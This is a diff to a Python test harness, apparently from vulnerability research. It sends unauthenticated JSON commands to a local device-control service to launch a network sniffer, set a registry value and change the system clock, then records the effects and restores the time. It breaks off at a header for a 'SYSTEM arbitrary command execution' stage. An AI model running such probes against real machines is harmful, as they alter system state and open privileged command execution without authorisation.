@@ -227,6 +227,45 @@ def set_local_time(t):
     return ok, ctypes.get_last_error()
 
 
+def watch_proc(substr, seconds=8.0, interval=0.2):
+    """高频轮询进程名（捕获短命进程）。"""
+    seen = set()
+    t0 = time.time()
+    while time.time() - t0 < seconds:
+        for name in procs():
+            if substr in name:
+                seen.add(name)
+        time.sleep(interval)
+    return sorted(seen)
+
+
+def dir_listing(path):
+    out = {}
+    if not path or not os.path.isdir(path):
+        return out
+    try:
+        names = os.listdir(path)
+    except OSError as exc:
+        return {"error": str(exc)}
+    for name in names:
+        try:
+            st = os.stat(os.path.join(path, name))
+        except OSError:
+            continue
+        out[name] = [st.st_size, int(st.st_mtime)]
+    return out
+
+
+def diff_listing(before, after):
+    added, changed = {}, {}
+    for name, meta in after.items():
+        if name not in before:
+            added[name] = meta
+        elif before[name] != meta:
+            changed[name] = meta
+    return {"added": added, "changed": changed}
+
+
 def file_info(path):
     try:
         st = os.stat(path)
@@ -354,11 +393,19 @@ def main():
             [p for n, p in procs().items() if n.startswith("devicecontrol")])},
         note="期望出现 DeviceControl_x64/x86.exe")
 
-    run("start-lissNet",
+    dir_before = dir_listing(install_dir)
+    liss_rec = run(
+        "start-lissNet",
         {"type": "start-lissNet", "ip": lan, "mac": "AA-BB-CC-DD-EE-FF",
-         "filepath": "C:\\oe_lissnet_probe.txt"}, "127.0.0.1", wait=2.5,
-        observe=lambda: {"liss_proc": [n for n in procs() if "lissnetinfo" in n]},
-        note="期望出现 LISSNetInfoSniffer.exe")
+         "filepath": "C:\\oe_lissnet_probe.txt"}, "127.0.0.1", wait=0.2,
+        observe=lambda: {
+            "liss_proc_seen": watch_proc("lissnetinfo", seconds=8.0),
+            "liss_output": file_info("C:\\oe_lissnet_probe.txt"),
+        },
+        note="高频轮询 8s 捕获短命进程；并检查 filepath 输出文件")
+    liss_rec["install_dir_diff"] = diff_listing(dir_before, dir_listing(install_dir))
+    log("    install_dir_diff: %s"
+        % json.dumps(liss_rec["install_dir_diff"], ensure_ascii=False)[:400])
 
     run("start-multiclient", {"type": "start-multiclient"}, "127.0.0.1", wait=2.0,
         observe=lambda: {"multiclient": bool(
@@ -410,21 +457,68 @@ def main():
         "127.0.0.1", wait=1.0, observe=reg_broadcast,
         note="期望 HKLM\\SOFTWARE\\OCloud\\Broadcasting = 1")
 
-    # ---------------- 阶段 G：改时间（记录并恢复） ----------------
+    # ---------------- 阶段 G：改时间（多格式候选 + 记录并恢复） ----------------
+    # 静态：FUN_0043ba00 用分隔符 "/" 把 time 切成 8 段数字
+    #       （年/月/日/星期/时/分/秒/毫秒），其它格式会静默失败。
     t_before = local_time_tuple()
-    t_target = time.localtime(time.mktime(t_before) + 90)
-    payload_time = time.strftime("%Y-%m-%d %H:%M:%S", t_target)
-    rec_time = run("set-time", {"type": "set-time", "time": payload_time},
-                   "127.0.0.1", wait=1.2,
-                   observe=lambda: {"local_time": time.strftime(
-                       "%Y-%m-%d %H:%M:%S", local_time_tuple())},
-                   note="期望系统本地时间前移约 90 秒")
-    rec_time["time_before"] = time.strftime("%Y-%m-%d %H:%M:%S", t_before)
-    rec_time["time_target"] = payload_time
+    epoch_before = time.mktime(t_before)
+    target = time.localtime(epoch_before + 600)
+    tgt_str = time.strftime("%Y-%m-%d %H:%M:%S", target)
+    candidates = [
+        ("slash8-dow0",
+         time.strftime("%Y/%m/%d", target) + "/0/" +
+         time.strftime("%H/%M/%S", target) + "/0"),
+        ("slash8-dow1",
+         time.strftime("%Y/%m/%d", target) + "/1/" +
+         time.strftime("%H/%M/%S", target) + "/0"),
+        ("slash7",
+         time.strftime("%Y/%m/%d", target) + "/" +
+         time.strftime("%H/%M/%S", target) + "/0"),
+        ("slash6",
+         time.strftime("%Y/%m/%d/%H/%M/%S", target)),
+        ("dash",
+         time.strftime("%Y-%m-%d %H:%M:%S", target)),
+        ("compact",
+         time.strftime("%Y%m%d%H%M%S", target)),
+    ]
+    time_trials = []
+    winner = None
+    for name, val in candidates:
+        before_s = time.strftime("%Y-%m-%d %H:%M:%S", local_time_tuple())
+        rec = send("127.0.0.1", {"type": "set-time", "time": val}, timeout=2.0)
+        time.sleep(1.2)
+        after_s = time.strftime("%Y-%m-%d %H:%M:%S", local_time_tuple())
+        moved = False
+        try:
+            moved = abs(time.mktime(time.strptime(after_s, "%Y-%m-%d %H:%M:%S"))
+                        - time.mktime(time.strptime(before_s, "%Y-%m-%d %H:%M:%S"))) > 60
+        except Exception:                                   # noqa: BLE001
+            moved = False
+        trial = {"format": name, "value": val, "before": before_s,
+                 "after": after_s, "moved": moved,
+                 "sent": rec["sent"], "error": rec["error"]}
+        time_trials.append(trial)
+        log("set-time[%s] %r -> before=%s after=%s moved=%s"
+            % (name, val, before_s, after_s, moved))
+        # 还原，避免影响后续步骤
+        set_local_time(t_before)
+        time.sleep(0.4)
+        if moved:
+            winner = trial
+            break
     ok_restore, err = set_local_time(t_before)
-    rec_time["restore_ok"] = ok_restore
-    rec_time["restore_error"] = err
-    log("set-time restore ok=%s errno=%s" % (ok_restore, err))
+    rec_time = {
+        "label": "set-time（多格式）", "host": "127.0.0.1", "payload": "",
+        "sent": True, "error": "", "replies": [], "new_procs": {},
+        "elapsed": 0, "note": "只有 / 分隔的 8 段格式才应生效",
+        "observed": {"trials": time_trials, "winner": winner,
+                     "time_before": time.strftime("%Y-%m-%d %H:%M:%S", t_before),
+                     "time_target": tgt_str,
+                     "restore_ok": ok_restore, "restore_error": err},
+    }
+    results.append(rec_time)
+    log("set-time winner=%s restore_ok=%s errno=%s"
+        % (winner, ok_restore, err))
 
     # ---------------- 阶段 I：SYSTEM 任意命令执行 ----------------
     marker = "C:\\Windows\\Temp\\oe_regress_marker.txt"
